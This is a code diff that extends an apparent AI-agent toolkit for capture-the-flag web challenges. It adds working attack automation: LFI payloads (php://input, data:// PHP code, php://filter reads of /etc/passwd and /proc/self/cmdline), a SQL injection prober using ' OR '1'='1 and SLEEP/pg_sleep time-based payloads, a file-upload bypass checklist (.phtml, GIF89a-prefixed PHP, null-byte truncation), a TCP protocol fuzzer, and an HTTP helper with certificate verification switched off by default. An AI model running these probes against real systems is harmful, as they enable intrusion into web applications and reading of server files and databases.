@@ -22,11 +22,14 @@ from __future__ import annotations
 
 import base64
 import hashlib
+import http.cookiejar
 import json
 import os
 import re
 import shlex
 import shutil
+import socket
+import ssl
 import subprocess
 import time
 import urllib.error
@@ -1002,7 +1005,7 @@ class ToolExtras:
         param = (param or "").strip()
         per_to = max(1, min(int(timeout or 8), 8))
         t_end = time.time() + max(60, per_to * 10)
-        st0, _h0, body0 = _http_get(url, per_to)
+        st0, _h0, body0 = self._http_raw(url, per_to, session=session)
         lines = [f"lfi_probe {url}"
                  + (f" param={param}" if param else "")
                  + f" — baseline status={st0} len={len(body0)}"]
@@ -1028,7 +1031,8 @@ class ToolExtras:
                 if time.time() > t_end or n_req >= 42:
                     break
                 n_req += 1
-                st, _hd, body = _http_get(probe_url, per_to)
+                st, _hd, body = self._http_raw(probe_url, per_to,
+                                               session=session)
                 ev = _lfi_evidence(body, payload)
                 if (not ev and st == 200 and body and body != body0
                         and len(body) > max(400, len(body0) * 2)):
@@ -1039,6 +1043,32 @@ class ToolExtras:
                     break
             if len(hits) >= 6:
                 break                           # 证据够了，别把靶子打疼
+        # 第八十三轮审计：GET-only 漏面——有的靶子参数从 POST body /
+        # php://input 读。前 3 条 payload 换 POST 再打一轮（+6 请求，
+        # 墙钟仍被 t_end 封顶）。cookie/header 已随 _http_raw 的会话
+        # 口径带上。注意不看 n_req——GET 档打完 42 发正是最该补 POST
+        # 的时候（靶子只认 body 不认 query）。
+        if not hits and keys:
+            for payload in ("../etc/passwd", "/etc/passwd", "php://input"):
+                if time.time() > t_end:
+                    break
+                for k in keys[:2]:
+                    if time.time() > t_end:
+                        break
+                    n_req += 1
+                    _form = urllib.parse.urlencode({k: payload}).encode()
+                    st, _hd, body = self._http_raw(
+                        url, per_to, method="POST", data=_form,
+                        headers={"Content-Type":
+                                 "application/x-www-form-urlencoded"},
+                        session=session)
+                    ev = _lfi_evidence(body, payload)
+                    if ev:
+                        hits.append(f"HIT [POST {k}={payload[:40]}] "
+                                    f"-> {ev[:200]}")
+                        break
+                if len(hits) >= 6:
+                    break
         lines.append(f"{n_req} request(s) fired.")
         if hits:
             lines += ["", "hits:"] + ["  " + h for h in hits]
@@ -1060,7 +1090,8 @@ class ToolExtras:
             return "web_forms: missing url."
         if "://" not in url:
             url = "http://" + url
-        st, _hd, body = _http_get(url, max(1, min(int(timeout or 10), 20)))
+        st, _hd, body = self._http_raw(url, max(1, min(int(timeout or 10), 20)),
+                                       session=session)
         if st == 0:
             return f"web_forms: {url} did not answer (status=0) — is the port alive?"
         if st >= 400:
@@ -1093,13 +1124,34 @@ class ToolExtras:
                 out.append(f"  fire: http method=GET url={f['action']}"
                            + (f"?{qs}" if qs else ""))
             else:
+                # 第八十三轮审计：file 字段给现成 files= 模板——http 工具
+                # 本来就支持 multipart（_encode_multipart），schema 也开了
+                # files 参数；旧版只丢一句「shell 里 curl -F」，模型经常
+                # 就此卡死。文本字段（CSRF 等）一并进 multipart。
+                file_fields = [n for n, t, _v in fields if t == "file" and n]
+                other_fields = [(n, v) for n, t, v in fields
+                                if n and t != "file"]
+                if file_fields:
+                    mp = [f'"{n}": ["{n}.phtml", "FILE-CONTENT"]'
+                          for n in file_fields[:3]]
+                    mp += [f'"{n}": "{v[:24]}"' for n, v in other_fields[:4]]
+                    out.append("  file fields: " + ", ".join(file_fields[:4])
+                               + " — upload-bypass checklist: rename to "
+                                 ".phtml/.php5/.phar; .htaccess/.user.ini; "
+                                 "double ext x.php.jpg (AddHandler); "
+                                 "GIF89a header + PHP body; MIME image/php; "
+                                 "%00 truncation (old PHP)")
+                    out.append(f"  fire: http method=POST url={f['action']} "
+                               "files={%s}" % ", ".join(mp))
+                    continue
                 qs = "&".join(f"{urllib.parse.quote_plus(n)}="
                               f"{urllib.parse.quote_plus(v or 'REPLACE')}"
                               for n, _t, v in fields[:16] if n)
-                out.append(f"  fire: http method=POST url={f['action']} "
-                           f'body="{qs}"' if qs else
-                           f"  fire: http method=POST url={f['action']} "
-                           f'(multipart for file fields — shell with curl -F)')
+                if qs:
+                    out.append(f"  fire: http method=POST url={f['action']} "
+                               f'body="{qs}"')
+                else:
+                    out.append(f"  fire: http method=POST url={f['action']}")
         if len(forms) > 8:
             out.append(f"... {len(forms) - 8} more form(s) omitted.")
         return "\n".join(out)
@@ -1116,7 +1168,8 @@ class ToolExtras:
             return "bin_triage: missing target (path or URL)."
         path = target
         if target.lower().startswith(("http://", "https://")):
-            st, _hd, body = _http_get(target, max(5, min(int(timeout or 40), 30)))
+            st, _hd, body = self._http_raw(
+                target, max(5, min(int(timeout or 40), 30)), session=session)
             if st == 0 or not body:
                 return (f"bin_triage: download {target} failed "
                         f"(status={st}, {len(body)} bytes).")
@@ -1215,11 +1268,12 @@ class ToolExtras:
         if "://" not in url:
             url = "http://" + url
         per_to = max(1, min(int(timeout or 8), 10))
-        _st, _hd, base_body = _http_get(url, per_to)
+        _st, _hd, base_body = self._http_raw(url, per_to, session=session)
         out = [f"ssrf_meta {url} — baseline status={_st} len={len(base_body)}"]
         hits = 0
         for name, src, hdrs in _META_SOURCES:
-            st, _h, body = _http_get(src, per_to, headers=hdrs)
+            st, _h, body = self._http_raw(src, per_to, headers=hdrs,
+                                          session=session)
             if st == 200 and body.strip():
                 hits += 1
                 fm = _FLAG_RE.search(body)
@@ -1242,7 +1296,8 @@ class ToolExtras:
         for k in keys:
             for name, src, hdrs in _META_SOURCES:
                 probe = _url_set_query(url, k, src)
-                st, _h, body = _http_get(probe, per_to, headers=hdrs)
+                st, _h, body = self._http_raw(probe, per_to, headers=hdrs,
+                                              session=session)
                 if st == 200 and body.strip() and body != base_body:
                     hits += 1
                     fm = _FLAG_RE.search(body)
@@ -1260,7 +1315,263 @@ class ToolExtras:
                        f"unlock the next hop; report_flag anything flag-shaped.")
         return "\n".join(out)
 
+    # ------------------------------------- 第八十三轮：sqli / proto 两件
+    # SQLi 自动化层缺位（弱模型一定漏）+ f1/f2 协议题只会反复 tcp——
+    # 与 lfi_probe 同规格：零 LLM 成本，一次调用出一页结论。
+    _SQLI_ERR_RE = re.compile(
+        r"(?i)(sql syntax|mysql_|pg_query|sqlite3?|unclosed quotation|"
+        r"quoted string|ora-\d|syntax error|warning mysql|fatal error|"
+        r"you have an error in your sql)")
+
+    def sqli_probe(self, url: str, param: str = "", timeout: int = 8,
+                   session: str = "") -> str:
+        """轻量 SQL 注入探针：引号报错 / 布尔盲注 / 时间盲注三发见分晓。
+
+        ① 值后加引号 -> 报错形状（syntax/mysql/warning…）= error-based；
+        ② ' OR '1'='1 vs ' OR '1'='2（数字参数用 AND 1=1/1=2）-> 两发 body
+           差异明显 = boolean-based；
+        ③ ' AND SLEEP(3)-- - / pg_sleep -> 单发耗时 >=2.5s = time-based。
+        param 不给就扫 URL 现有 query 键（封顶 4 个）。命中给证据行，
+        全空指向 sqlmap_scan 深扫。每参数 ~4 发，总请求封顶 14。
+        """
+        url = (url or "").strip()
+        if not url:
+            return "sqli_probe: missing url."
+        if "://" not in url:
+            url = "http://" + url
+        per_to = max(1, min(int(timeout or 8), 12))
+        t_end = time.time() + max(20, per_to * 2)
+        st0, _h0, body0 = self._http_raw(url, per_to, session=session)
+        lines = [f"sqli_probe {url}"
+                 + (f" param={param}" if param else "")
+                 + f" — baseline status={st0} len={len(body0)}"]
+        keys: list = []
+        if param:
+            keys = [param]
+        else:
+            try:
+                qs = urllib.parse.urlsplit(url).query
+                keys = [k for k, _ in
+                        urllib.parse.parse_qsl(qs, keep_blank_values=True)][:4]
+            except ValueError:
+                keys = []
+        if not keys:
+            lines.append("no query params — pass param= explicitly.")
+            return "\n".join(lines)
+        hits: list = []
+        n_req = 0
+        for k in keys:
+            if time.time() > t_end or n_req >= 14:
+                break
+            base_val = ""
+            try:
+                qs = urllib.parse.parse_qsl(
+                    urllib.parse.urlsplit(url).query, keep_blank_values=True)
+                base_val = next((v for kk, v in qs if kk == k), "")
+            except ValueError:
+                pass
+            numeric = base_val.strip().lstrip("-").isdigit()
+            # ① 引号报错
+            n_req += 1
+            uq = _url_set_query(url, k, base_val + ("'" if not numeric else "'"))
+            st, _h, body = self._http_raw(uq, per_to, session=session)
+            if (self._SQLI_ERR_RE.search(body) or st >= 500
+                    or (st != st0 and len(body) < len(body0) // 2 + 40)):
+                hits.append(f"ERROR-BASED ?{k}=' -> status={st}, "
+                            f"body {len(body0)}->{len(body)} "
+                            f"(marker: {(self._SQLI_ERR_RE.search(body) or ['?'])[0] if self._SQLI_ERR_RE.search(body) else 'shape'})")
+            if time.time() > t_end or n_req >= 14:
+                continue
+            # ② 布尔盲注
+            if numeric:
+                ua, ub = (_url_set_query(url, k, base_val + " AND 1=1"),
+                          _url_set_query(url, k, base_val + " AND 1=2"))
+            else:
+                ua, ub = (_url_set_query(url, k, base_val + "' OR '1'='1"),
+                          _url_set_query(url, k, base_val + "' OR '1'='2"))
+            n_req += 1
+            _sa, _ha, ba = self._http_raw(ua, per_to, session=session)
+            n_req += 1
+            _sb, _hb, bb = self._http_raw(ub, per_to, session=session)
+            if _sa == _sb and abs(len(ba) - len(bb)) > 40:
+                hits.append(f"BOOLEAN-BASED ?{k}= -> true/false bodies "
+                            f"differ {len(ba)} vs {len(bb)} (status {_sa})")
+            elif _sa != _sb and (len(ba) > len(bb) + 40 or len(bb) > len(ba) + 40):
+                hits.append(f"BOOLEAN-BASED ?{k}= -> true/false bodies "
+                            f"differ {len(ba)} vs {len(bb)} (status {_sa}/{_sb})")
+            if time.time() > t_end or n_req >= 14:
+                continue
+            # ③ 时间盲注（mysql SLEEP / pg_sleep 各一发，谁慢算谁）
+            for fn in ("SLEEP(3)", "pg_sleep(3)"):
+                if time.time() > t_end or n_req >= 14:
+                    break
+                n_req += 1
+                ut = _url_set_query(
+                    url, k, base_val + ("' AND " if not numeric else " AND ")
+                    + fn + "-- -")
+                t0 = time.time()
+                _st, _h, _b = self._http_raw(ut, per_to, session=session)
+                el = time.time() - t0
+                if el >= 2.5:
+                    hits.append(f"TIME-BASED ?{k}= {fn} -> {el:.1f}s "
+                                f"(status {_st})")
+                    break
+        lines.append(f"{n_req} request(s) fired.")
+        if hits:
+            lines += ["", "hits:"] + ["  " + h for h in hits[:6]]
+            lines.append("next: sqlmap_scan for the full pass "
+                         "(--batch --technique=BEUST), or hand-craft payloads.")
+        else:
+            lines.append("no injection shape — try sqlmap_scan anyway "
+                         "(level 2+ finds second-order), or the param is "
+                         "not injectable; move on.")
+        return "\n".join(lines)
+
+    _PROTO_PROBES = ("HELP", "LIST", "STATUS", "INFO", "VERSION",
+                     "GET", "PUT", "AUTH", "PING")
+
+    def proto_sweep(self, host: str, port, timeout: int = 8,
+                    session: str = "") -> str:
+        """自定义 TCP 服务分诊（f1/f2 协议题的教训）。
+
+        bin_triage 只管文件；协议题的打法是「一字节一字节喂」。这里把
+        第一轮侦察压成一次调用：空 payload 读 banner，然后逐个发
+        HELP/LIST/STATUS/INFO/VERSION/GET/PUT/AUTH/PING/空行/长行/单字节，
+        每个探词记一行首响应；最后小结哪些词有应答、连接是否被关。
+        模型看完这张表就知道该跟服务说什么话，而不是盲发 tcp。
+        """
+        host = (host or "").strip()
+        try:
+            port = int(port)
+        except (TypeError, ValueError):
+            return "proto_sweep: port must be an integer."
+        if not host:
+            return "proto_sweep: missing host."
+        t_end = time.time() + max(6, min(int(timeout or 8), 20))
+        lines = [f"proto_sweep {host}:{port}"]
+        try:
+            sock = socket.create_connection((host, port),
+                                            timeout=max(2, int(timeout or 8)))
+        except OSError as e:
+            return f"proto_sweep: connect failed: {e}"
+        sock.settimeout(max(2, int(timeout or 8)))
+        answered: list = []
+        try:
+            # banner：先收一口（有些服务连上来就说）
+            try:
+                banner = sock.recv(4096).decode("utf-8", "replace")
+            except (OSError, socket.timeout):
+                banner = ""
+            if banner.strip():
+                lines.append("banner: " + banner.strip()[:160]
+                             .replace("\n", " | "))
+            probes = list(self._PROTO_PROBES) + ["", "A" * 80, "x"]
+            for word in probes:
+                if time.time() > t_end:
+                    lines.append(f"... budget out after "
+                                 f"{len(answered)} answered probe(s)")
+                    break
+                payload = (word + "\n") if word else ("\n" if word == ""
+                                                      else word + "\n")
+                try:
+                    sock.sendall(payload.encode())
+                except OSError as e:
+                    lines.append(f"  {word or '(empty)':<8} -> send failed: {e}")
+                    break
+                try:
+                    resp = sock.recv(4096).decode("utf-8", "replace")
+                except (OSError, socket.timeout):
+                    resp = ""
+                if resp.strip():
+                    answered.append(word or "(empty)")
+                    lines.append(f"  {word or '(empty)':<8} -> "
+                                 + resp.strip()[:140].replace("\n", " | "))
+                else:
+                    lines.append(f"  {word or '(empty)':<8} -> (no reply)")
+            # 长度/格式边界：再来一发超长行看会不会炸/截断
+            if time.time() < t_end:
+                try:
+                    sock.sendall(("Z" * 512 + "\n").encode())
+                    resp = sock.recv(4096).decode("utf-8", "replace")
+                    lines.append("  (512B line) -> "
+                                 + (resp.strip()[:120].replace("\n", " | ")
+                                    if resp.strip() else "(no reply)"))
+                except OSError:
+                    pass
+        finally:
+            try:
+                sock.close()
+            except OSError:
+                pass
+        if answered:
+            lines.append(f"summary: {len(answered)} probe(s) answered "
+                         f"({', '.join(answered[:8])}) — the service speaks "
+                         f"these words; keep the session (tcp session=) and "
+                         f"build on them.")
+        else:
+            lines.append("summary: nothing answered — binary protocol? "
+                         "try tcp with encoding=hex, or send nothing and "
+                         "just read the banner.")
+        return "\n".join(lines)
+
     # ------------------------------------------------------------- 状态盒
+    def _http_raw(self, url: str, timeout: int = 8, method: str = "GET",
+                  data: bytes | str | None = None,
+                  headers: dict | None = None, session: str = "") -> tuple:
+        """第八十三轮审计：扩展层这批工具的公共 HTTP 口径——与 tools.http
+        同规格，不再各自裸奔。
+
+        旧 _http_get 的三个坑（用户审计原话）：
+          ① urlopen 默认校验证书，不读 http_verify —— 自签靶场上
+             lfi_probe/web_forms/ssrf_meta 全部 status=0，形同虚设；
+          ② 不带 cookie jar —— session 形参收了没用，登录后才能访问的
+             LFI/表单打不了；
+          ③ 只有 GET —— POST body / 自定义 headers 无从表达。
+        这里一次补齐：http_verify=False（默认）挂不校验 context；cookie
+        jar 按 (session, netloc) 键控（跨调用保持、跨题不串味）；支持
+        method/data/headers。永不抛：status 0 = 连接级失败。
+        """
+        req = urllib.request.Request(url, headers=dict(headers or {}),
+                                     method=method, data=data)
+        req.add_header("User-Agent", "Mozilla/5.0 (qzz-agent)")
+        netloc = urllib.parse.urlparse(url).netloc
+        ckey = (session or "_", netloc)
+        jar: http.cookiejar.CookieJar | None = None
+        try:
+            with self._cookies_lock:
+                jar = self._cookie_jars.get(ckey)
+                if jar is None:
+                    jar = http.cookiejar.CookieJar()
+                    self._cookie_jars[ckey] = jar
+        except Exception:                                   # noqa: BLE001
+            jar = http.cookiejar.CookieJar()
+        handlers = [urllib.request.HTTPCookieProcessor(jar)]
+        opener = urllib.request.build_opener(*handlers)
+        if not getattr(self, "http_verify", False):
+            ctx = ssl.create_default_context()
+            ctx.check_hostname = False
+            ctx.verify_mode = ssl.CERT_NONE
+            opener = urllib.request.build_opener(
+                urllib.request.HTTPSHandler(context=ctx), *handlers)
+        try:
+            with opener.open(req, timeout=max(1, int(timeout))) as r:
+                raw = r.read(400_000)
+                hdrs = ({k.lower(): v for k, v in r.headers.items()}
+                        if r.headers else {})
+                return (int(getattr(r, "status", 0) or 0), hdrs,
+                        _decode_body(raw, hdrs.get("content-type", "")))
+        except urllib.error.HTTPError as e:
+            try:
+                raw = e.read(400_000)
+            except Exception:                               # noqa: BLE001
+                raw = b""
+            hdrs = ({k.lower(): v for k, v in e.headers.items()}
+                    if e.headers else {})
+            return (int(e.code or 0), hdrs,
+                    _decode_body(raw, hdrs.get("content-type", "")))
+        except Exception:                                   # noqa: BLE001
+            return 0, {}, ""                                # URLError/超时/垃圾 URL
+
     def _ext_state(self) -> dict:
         """扩展层的可变状态（监听 socket、持久 bash）。
 
@@ -1830,6 +2141,12 @@ def _lfi_payloads() -> list:
                 "settings.py", "db.php", "main.php", "../index.php",
                 "../config.php", "../flag.txt"):
         out.append("php://filter/convert.base64-encode/resource=" + res)
+    # 第八十三轮审计补边界：php://input（读 POST body）、data:// 内联
+    # 内容（allow_url_include 开着就是稳）、cmdline 的 filter 读法。
+    out += ["php://input",
+            "data://text/plain,<?php echo 'qzz';?>",
+            "data://text/plain;base64,QUJDREVG",
+            "php://filter/convert.base64-encode/resource=/proc/self/cmdline"]
     return out
 
 
